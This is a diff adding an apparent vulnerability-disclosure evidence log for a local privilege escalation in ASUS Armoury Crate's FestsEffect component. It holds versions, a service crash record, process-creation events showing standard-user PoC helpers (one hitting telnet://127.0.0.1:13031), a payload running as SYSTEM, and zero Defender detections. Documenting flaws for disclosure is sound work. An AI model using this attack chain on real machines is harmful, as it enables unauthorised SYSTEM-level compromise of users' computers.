@@ -1,0 +1,30 @@
+--- versions
+Windows 11 26H2 build 26300.10253; Armoury Crate app 6.7.6.0; ArmouryCrate.Service.exe 6.7.4.0; ROG Live Service 3.7.6.0
+Windows time zone: UTC; all times below are UTC
+--- proof
+ASUS Armoury Crate FestsEffect PoC - benign proof payload
+utc=2026-12-27 22:34:28
+token_user_sid=S-1-5-18  (NT AUTHORITY\SYSTEM)
+integrity_level=S-1-16-16384  (System)
+host_exe=C:\ProgramData\ASUS\FestsEffect\data\FestivalExecutionProvider\CustomShape.exe
+pid=10692
+----
+owner: BUILTIN\Administrators
+--- service crash
+12/27/2026 22:33:23 The Armoury Crate Service service terminated unexpectedly.  It has done this 1 time(s).  The following corrective action will be taken in 5000 milliseconds: Restart the service.
+12/27/2026 22:33:18 Faulting application name: ArmouryCrate.Service.exe, version: 6.7.4.0, time stamp: 0x6aa3632f
+ Faulting module name: ucrtbase.dll, version: 10.0.26100.10248, time stamp: 0xc516c2e3
+ Exception code: 0xc0000409
+ Fault offset: 0x00000000000a527e
+
+--- 4688
+12/27/2026 22:34:19 new=C:\ProgramData\ASUS\FestsEffect\data\FestivalExecutionProvider\CustomShape.exe parent=C:\Program Files\ASUS\Armoury Crate Service\ArmouryCrate.Service.exe user=S-1-5-18 label=S-1-16-16384 cmd=C:\ProgramData\ASUS\FestsEffect\data\FestivalExecutionProvider\CustomShape.exe C:\ProgramData\ASUS\FestsEffect\data\PoCEgg39724
+12/27/2026 22:33:59 new=C:\Users\std\AppData\Local\ACFestPoC\bus\acbus.exe parent=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe user=S-1-5-21-3030969659-2253989072-110966793-1002 label=S-1-16-8192 cmd="C:\Users\std\AppData\Local\ACFestPoC\bus\acbus.exe" 
+12/27/2026 22:33:16 new=C:\Users\std\AppData\Local\ACFestPoC\gate\c.exe parent=C:\Windows\System32\cmd.exe user=S-1-5-21-3030969659-2253989072-110966793-1002 label=S-1-16-8192 cmd="C:\Users\std\AppData\Local\ACFestPoC\gate\c.exe"  -s -m 10 telnet://127.0.0.1:13031 
+12/27/2026 22:32:46 new=C:\Users\std\AppData\Local\ACFestPoC\bus\acbus.exe parent=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe user=S-1-5-21-3030969659-2253989072-110966793-1002 label=S-1-16-8192 cmd="C:\Users\std\AppData\Local\ACFestPoC\bus\acbus.exe" 
+12/27/2026 22:32:16 new=C:\Users\std\AppData\Local\ACFestPoC\bus\acbus.exe parent=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe user=S-1-5-21-3030969659-2253989072-110966793-1002 label=S-1-16-8192 cmd="C:\Users\std\AppData\Local\ACFestPoC\bus\acbus.exe" 
+--- defender
+detections: 0
+rt True tamper True sig 1.467.204.0 excl []
+--- owner
+DESKTOP-7K2QF9M\std
